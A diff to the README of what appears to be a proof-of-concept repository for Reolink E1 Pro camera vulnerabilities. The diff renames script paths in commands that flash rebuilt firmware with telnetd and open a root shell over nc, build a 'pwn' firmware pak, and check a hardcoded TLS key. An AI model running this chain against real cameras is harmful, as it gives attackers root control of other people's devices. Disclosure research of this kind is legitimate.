@@ -18,7 +18,7 @@ Root a factory-fresh E1 Pro (downloads the matching firmware, rebuilds it with
 a 1 KB static telnetd, flashes it):
 
 ```bash
-uv run poc/3-baichuan-chain/root9000.py root <camera-ip>
+uv run poc/3-baichuan-chain/main.py root <camera-ip>
 sleep 60
 nc <camera-ip> 23   # uid=0(root)
 ```
@@ -26,12 +26,12 @@ nc <camera-ip> 23   # uid=0(root)
 Other entry points:
 
 ```bash
-uv run poc/3-baichuan-chain/root9000.py probe <camera-ip>          # read-only VersionInfo
-uv run poc/3-baichuan-chain/build_pwn_pak.py <stock.pak> out.pak   # build pak only
-uv run poc/2-hardcoded-tls-key/keycheck.py <image>                 # TLS key md5
-uv run poc/1-unsigned-firmware/pak.py list|extract|build <pak> ... # pak tool
+uv run poc/3-baichuan-chain/main.py probe <camera-ip>            # read-only VersionInfo
+uv run poc/1-unsigned-firmware/main.py build-pwn <stock.pak> out.pak  # build pak only
+uv run poc/2-hardcoded-tls-key/main.py <image>                   # TLS key md5
+uv run poc/1-unsigned-firmware/main.py list|extract|build <pak> ...   # pak tool
 ```
 
 Building needs `mksquashfs`, `unsquashfs`, and `ubinize` (mtd-utils);
-`root9000.py` declares `pycryptodome`. Baichuan framing/crypto ported from
+`poc/3-baichuan-chain/main.py` declares `pycryptodome`. Baichuan framing/crypto ported from
 [reolink_aio](https://github.com/starkillerOG/reolink_aio) (MIT).
